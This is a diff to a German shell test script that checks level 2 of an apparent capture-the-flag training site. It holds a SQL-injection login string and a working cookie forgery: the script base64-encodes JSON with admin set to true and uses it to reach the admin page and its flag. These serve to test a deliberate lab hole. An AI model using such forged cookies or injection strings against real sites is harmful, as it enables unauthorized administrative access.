@@ -43,6 +43,27 @@ if grep -q 'stimmt nicht' <<<"$(submit "$J" 1 'FLAG{falsch}')"; then ok "falsche
 if grep -q 'Level 1 gelöst' <<<"$(submit "$J" 1 "$flag")"; then ok "richtige Flag akzeptiert"; else bad "richtige Flag abgelehnt"; fi
 if grep -q 'class="badge">gelöst' <<<"$(curl -s -b "$J" "$BASE/")"; then ok "Fortschritt gespeichert"; else bad "Fortschritt fehlt"; fi
 
+echo "Level 2"
+J="$WORK/l2"
+page=$(curl -s -b "$J" -c "$J" -d 'username=gast' -d 'password=gast' "$BASE/level2/")
+if grep -q 'Eingeloggt als <strong>gast' <<<"$page"; then ok "Gast-Login"; else bad "Gast-Login"; fi
+page=$(curl -s -b "$J" "$BASE/level2/?page=admin")
+if grep -q 'Zugriff verweigert' <<<"$page" && [ -z "$(flag_of <<<"$page")" ]; then
+    ok "Gast kommt nicht in den Admin-Bereich"; else bad "Admin-Bereich offen"; fi
+page=$(curl -s -d "username=admin' OR '1'='1" -d "password=' OR '1'='1" "$BASE/level2/")
+if grep -q 'falsch' <<<"$page"; then ok "Login ist nicht per SQL-Injection zu umgehen"; else bad "Login angreifbar"; fi
+cookie=$(awk '$6 == "l2_member" { print $7 }' "$J")
+if [ "$(printf '%s' "$cookie" | base64 -d 2>/dev/null)" = '{"user":"gast","admin":false}' ]; then
+    ok "Cookie enthält Base64-JSON"; else bad "Cookie unerwartet: $cookie"; fi
+forged=$(printf '%s' '{"user":"gast","admin":true}' | base64 | tr -d '\n')
+page=$(curl -s -b "l2_member=$forged" "$BASE/level2/?page=admin")
+flag=$(flag_of <<<"$page")
+if [ -n "$flag" ]; then ok "gefälschter Cookie liefert die Flag"; else bad "Exploit funktioniert nicht"; fi
+text_true=$(printf '%s' '{"user":"gast","admin":"true"}' | base64 | tr -d '\n')
+page=$(curl -s -b "l2_member=$text_true" "$BASE/level2/?page=admin")
+if [ -z "$(flag_of <<<"$page")" ]; then ok "\"true\" als Text reicht nicht"; else bad "String-Vergleich zu locker"; fi
+if grep -q 'Level 2 gelöst' <<<"$(submit "$J" 2 "$flag")"; then ok "richtige Flag akzeptiert"; else bad "richtige Flag abgelehnt"; fi
+
 echo
 if [ "$fails" -eq 0 ]; then echo "Alle Prüfungen bestanden."; else echo "$fails Prüfung(en) fehlgeschlagen."; fi
 exit "$fails"
